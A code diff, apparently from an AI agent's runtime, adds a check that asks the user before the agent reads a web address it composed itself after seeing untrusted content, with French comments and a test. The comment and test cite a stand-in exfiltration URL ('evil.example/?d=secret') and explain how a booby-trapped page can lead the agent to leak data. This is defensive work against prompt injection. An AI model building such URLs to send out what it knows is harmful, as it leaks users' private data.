@@ -833,6 +833,8 @@ impl Core {
             })
             .map(|(c, v)| ((*c).clone(), v.clone()))
             .expect("at least one capability");
+        let (deciding, verdict) =
+            self.harden_web_link(t, &name, &arguments, planned, deciding, verdict);
 
         let request = self.next_request;
         let why = if name == PLAN_TOOL {
@@ -993,6 +995,59 @@ impl Core {
             ));
         }
         Ok(required)
+    }
+
+    /// `web_read` d'une tâche non fiable : une adresse que la recherche ou
+    /// une page lue a rendue se lit comme les autres ; une adresse que
+    /// l'agent a composée lui-même est une sortie possible (une page piégée
+    /// peut lui faire écrire `https://evil.example/?d=<ce qu'il sait>`).
+    /// Elle passe par la case `untrusted.network` de Settings › Safety
+    /// (Balanced : demander), comme un envoi. Une étape d'un plan approuvé
+    /// a été vue telle quelle par l'utilisateur.
+    fn harden_web_link(
+        &self,
+        t: &crate::core::Task,
+        name: &str,
+        arguments: &serde_json::Value,
+        planned: Option<usize>,
+        deciding: Capability,
+        verdict: crate::policy::Verdict,
+    ) -> (Capability, crate::policy::Verdict) {
+        if name != hubio_tools::web::READ_TOOL || !t.labels.untrusted || planned.is_some() {
+            return (deciding, verdict);
+        }
+        let Some(Ok((url, host))) = arguments["url"].as_str().map(hubio_tools::web::web_address)
+        else {
+            return (deciding, verdict);
+        };
+        if t.web_links.contains(&url) {
+            return (deciding, verdict);
+        }
+        let Ok(send) = Capability::new("net", &host, "send") else {
+            return (deciding, verdict);
+        };
+        let hardened = crate::labels::harden(
+            t.labels,
+            t.untrusted_from.as_deref(),
+            &send,
+            verdict.clone(),
+            &self.policy.safety,
+        );
+        if hardened.decision > verdict.decision {
+            let reason = format!(
+                "this address was not in a search result or a page read by this task, and the task read untrusted content ({}): it could carry data out",
+                t.untrusted_from.as_deref().unwrap_or("an untrusted source")
+            );
+            (
+                deciding,
+                crate::policy::Verdict {
+                    decision: hardened.decision,
+                    reason,
+                },
+            )
+        } else {
+            (deciding, verdict)
+        }
     }
 
     /// Évaluation d'une étape du plan approuvé : l'approbation du plan vaut
@@ -1222,6 +1277,15 @@ impl Core {
             .unwrap_or_default();
         let (touched, source) = self.labels.of_call(&capabilities);
         let labels = labels.union(touched);
+        if !is_error
+            && matches!(
+                ticket.tool.name(),
+                hubio_tools::web::SEARCH_TOOL | hubio_tools::web::READ_TOOL
+            )
+            && let Some(t) = self.tasks.get_mut(&ticket.task)
+        {
+            t.web_links.extend(web_links_of(&content));
+        }
         let (content, truncated) = hubio_tools::truncate(content);
         let blob = match self.journal.put_blob(&content) {
             Ok(b) => b,
@@ -1761,6 +1825,28 @@ impl Core {
     }
 }
 
+/// Les adresses qu'une réponse de `web_search` ou `web_read` donne à
+/// l'agent (`url` des résultats, adresse lue, `moved_to`), normalisées.
+fn web_links_of(content: &str) -> Vec<String> {
+    let Ok(v) = serde_json::from_str::<serde_json::Value>(content) else {
+        return Vec::new();
+    };
+    let mut raw: Vec<&str> = Vec::new();
+    for key in ["url", "moved_to"] {
+        if let Some(u) = v[key].as_str() {
+            raw.push(u);
+        }
+    }
+    if let Some(results) = v["results"].as_array() {
+        raw.extend(results.iter().filter_map(|r| r["url"].as_str()));
+    }
+    raw.into_iter()
+        .filter_map(|u| hubio_tools::web::web_address(u).ok())
+        .map(|(url, _)| url)
+        .take(64)
+        .collect()
+}
+
 #[cfg(test)]
 mod tests {
     use std::path::Path;
@@ -1850,7 +1936,7 @@ mod tests {
         let listener = std::os::unix::net::UnixListener::bind(&socket).unwrap();
         let server = std::thread::spawn(move || {
             let mut seen = Vec::new();
-            for _ in 0..2 {
+            for _ in 0..3 {
                 let (stream, _) = listener.accept().unwrap();
                 let mut line = String::new();
                 BufReader::new(stream.try_clone().unwrap())
@@ -1901,6 +1987,22 @@ mod tests {
         let t = core.task(task).unwrap();
         assert!(t.labels.untrusted);
         assert_eq!(t.untrusted_from.as_deref(), Some("a Web search"));
+
+        // Une adresse rendue par la recherche se lit sans demander ; une
+        // adresse composée par l'agent (après du contenu non fiable) est une
+        // sortie possible : elle demande.
+        let read = |core: &mut Core, op: &str, url: &str| {
+            let step = core.handle_as(
+                &agent,
+                serde_json::from_value(json!({"method": "call_tool", "params": {"task": task, "op": op, "name": "web_read", "arguments": {"url": url}, "reason": "lire"}})).unwrap(),
+            );
+            assert!(step.ok, "{:?}", step.error);
+            step.result.unwrap()
+        };
+        let r = read(&mut core, "1.1.2", "https://www.vueling.com/");
+        assert_eq!(r["status"], "done", "{r}");
+        let r = read(&mut core, "1.1.3", "https://evil.example/?d=secret");
+        assert_eq!(r["status"], "pending", "{r}");
 
         // Une tâche privée (elle a lu un fichier de l'utilisateur) demande.
         let private = run(
